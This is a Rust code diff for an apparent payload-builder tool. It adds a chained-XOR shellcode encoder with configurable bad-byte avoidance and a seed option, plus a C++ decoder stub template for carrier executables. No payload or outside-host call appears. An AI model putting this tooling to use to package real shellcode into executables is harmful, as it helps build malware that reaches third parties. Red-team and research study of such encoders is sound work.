@@ -4,7 +4,7 @@ use std::path::Path;
 use clap::ValueEnum;
 use serde::Serialize;
 
-use crate::chainxor::{ChainXorEncoder, ChainXorError};
+use crate::chainxor::ChainXorEncoder;
 use crate::config::RunContext;
 use crate::encoder::{self, BadCharSet, ByteEncoder};
 use crate::error::{redact, FatratError};
@@ -21,8 +21,6 @@ mod pe;
 pub use pe::pe_ids;
 
 const BADCHARS: &[u8] = &[0x00];
-// (255/256)^2048 ≈ 3e-4 per seed; beyond this the 1e6-seed search in chainxor.rs cannot succeed.
-const CHAINXOR_MAX_LEN: usize = 2048;
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq, ValueEnum, Serialize)]
 #[value(rename_all = "kebab-case")]
@@ -73,6 +71,7 @@ impl EncoderKind {
 pub enum Template {
     Carrier,
     MmxDecoder,
+    ChainXorDecoder,
 }
 
 impl Template {
@@ -80,6 +79,7 @@ impl Template {
         match self {
             Self::Carrier => "carrier.cpp",
             Self::MmxDecoder => "mmx_decoder.cpp",
+            Self::ChainXorDecoder => "chainxor_decoder.cpp",
         }
     }
 
@@ -87,6 +87,7 @@ impl Template {
         match self {
             Self::Carrier => include_str!("../templates/cpp/carrier.cpp"),
             Self::MmxDecoder => include_str!("../templates/cpp/mmx_decoder.cpp"),
+            Self::ChainXorDecoder => include_str!("../templates/cpp/chainxor_decoder.cpp"),
         }
     }
 }
@@ -97,29 +98,36 @@ pub struct BuildSpec {
     pub template: Template,
     pub encoder: Option<EncoderKind>,
     pub out: Option<String>,
+    /// Bytes the serialized blob must not contain (header and seed table included).
+    pub badchars: Vec<u8>,
+    /// Exact chainxor master seed; the chunk seeds are still searched.
+    pub seed: Option<u64>,
 }
 
 impl BuildSpec {
     pub fn new(target: Target, encoder: Option<EncoderKind>, out: Option<String>) -> Self {
-        let template = if encoder == Some(EncoderKind::Mmx) {
-            Template::MmxDecoder
-        } else {
-            Template::Carrier
+        let template = match encoder {
+            Some(EncoderKind::Mmx) => Template::MmxDecoder,
+            Some(EncoderKind::ChainXor) => Template::ChainXorDecoder,
+            None => Template::Carrier,
         };
         Self {
             target,
             template,
             encoder,
             out,
+            badchars: BADCHARS.to_vec(),
+            seed: None,
         }
     }
 
     pub fn validate(&self) -> Result<(), FatratError> {
-        if self.encoder.is_some() && self.target != Target::WindowsX86Gnu {
+        // mmx decodes with 32-bit MMX inline asm; chainxor is portable C++ and needs no asm.
+        if self.encoder == Some(EncoderKind::Mmx) && self.target != Target::WindowsX86Gnu {
             return Err(spec_error(
                 "/encoder",
-                self.encoder.unwrap_or(EncoderKind::Mmx).name(),
-                "encoders mmx and chainxor require target windows-x86-gnu (32-bit decoder stubs only)",
+                EncoderKind::Mmx.name(),
+                "encoder mmx requires target windows-x86-gnu (32-bit MMX decoder stub)",
             ));
         }
         if self.template == Template::MmxDecoder && self.encoder != Some(EncoderKind::Mmx) {
@@ -127,6 +135,21 @@ impl BuildSpec {
                 "/template",
                 "mmx_decoder",
                 "template mmx_decoder requires encoder mmx",
+            ));
+        }
+        if self.template == Template::ChainXorDecoder && self.encoder != Some(EncoderKind::ChainXor)
+        {
+            return Err(spec_error(
+                "/template",
+                "chainxor_decoder",
+                "template chainxor_decoder requires encoder chainxor",
+            ));
+        }
+        if self.seed.is_some() && self.encoder != Some(EncoderKind::ChainXor) {
+            return Err(spec_error(
+                "/seed",
+                "seed",
+                "--seed only applies to --encoder chainxor",
             ));
         }
         if let Some(out) = &self.out {
@@ -240,7 +263,7 @@ pub async fn build(
             sha256: None,
         });
     }
-    let rendered = render(spec.template, &encode(spec.encoder, &input)?)?;
+    let rendered = render(spec.template, &encode(spec, &input)?)?;
     std::fs::write(&src, rendered)?;
     compile(ctx, spec.target, &args, &src, &staged).await?;
     let verified = verify::verify_or_retain(ctx, &staged, ArtifactKind::Pe)?;
@@ -300,13 +323,13 @@ struct Encoded {
     data: Vec<u8>,
 }
 
-fn encode(encoder: Option<EncoderKind>, input: &[u8]) -> Result<Encoded, FatratError> {
+fn encode(spec: &BuildSpec, input: &[u8]) -> Result<Encoded, FatratError> {
     let real_len = input.len();
     let fail = |reason: String| spec_error("/shellcode", &format!("{real_len} bytes"), &reason);
     let padded_len = encoder::padded_len(real_len, 8)
         .ok_or_else(|| fail("input length overflows block alignment".into()))?;
-    let bad = BadCharSet::from_slice(BADCHARS);
-    let encoded = match encoder {
+    let bad = BadCharSet::from_slice(&spec.badchars);
+    let encoded = match spec.encoder {
         None => Encoded {
             real_len,
             padded_len: real_len,
@@ -314,7 +337,7 @@ fn encode(encoder: Option<EncoderKind>, input: &[u8]) -> Result<Encoded, FatratE
             data: input.to_vec(),
         },
         Some(EncoderKind::Mmx) => {
-            let enc = MmxEncoder::for_badchars(input, BADCHARS).map_err(|e| match e {
+            let enc = MmxEncoder::for_badchars(input, &spec.badchars).map_err(|e| match e {
                 MmxError::EmptyInput => fail("empty file".into()),
                 MmxError::NoKeyFound => fail("no mmx key keeps the output free of 0x00".into()),
             })?;
@@ -337,18 +360,11 @@ fn encode(encoder: Option<EncoderKind>, input: &[u8]) -> Result<Encoded, FatratE
             }
         }
         Some(EncoderKind::ChainXor) => {
-            if real_len > CHAINXOR_MAX_LEN {
-                return Err(fail(format!(
-                    "longer than {CHAINXOR_MAX_LEN} bytes: chainxor cannot keep its output free of 0x00"
-                )));
+            let enc = match spec.seed {
+                Some(seed) => ChainXorEncoder::with_master_seed(input, &spec.badchars, seed),
+                None => ChainXorEncoder::for_badchars(input, &spec.badchars),
             }
-            let enc = ChainXorEncoder::for_badchars(input, BADCHARS).map_err(|e| match e {
-                ChainXorError::EmptyInput => fail("empty file".into()),
-                ChainXorError::ZeroSeed => fail(e.to_string()),
-                ChainXorError::NoSeedFound => {
-                    fail("no chainxor seed keeps the output free of 0x00".into())
-                }
-            })?;
+            .map_err(|e| fail(e.to_string()))?;
             let data = enc.encode(input);
             let round_trip = enc
                 .decode_with_len(&data, real_len)
@@ -368,6 +384,14 @@ fn encode(encoder: Option<EncoderKind>, input: &[u8]) -> Result<Encoded, FatratE
             }
         }
     };
+    // Zero false successes: a blob that still carries badchars is a failed build,
+    // not a metric to log. Covers the header and the seed table, not just the data.
+    if spec.encoder.is_some() && !bad.is_clean(&encoded.data) {
+        return Err(fail(format!(
+            "the serialized blob still contains {} badchars",
+            bad.occurrences(&encoded.data)
+        )));
+    }
     Ok(encoded)
 }
 
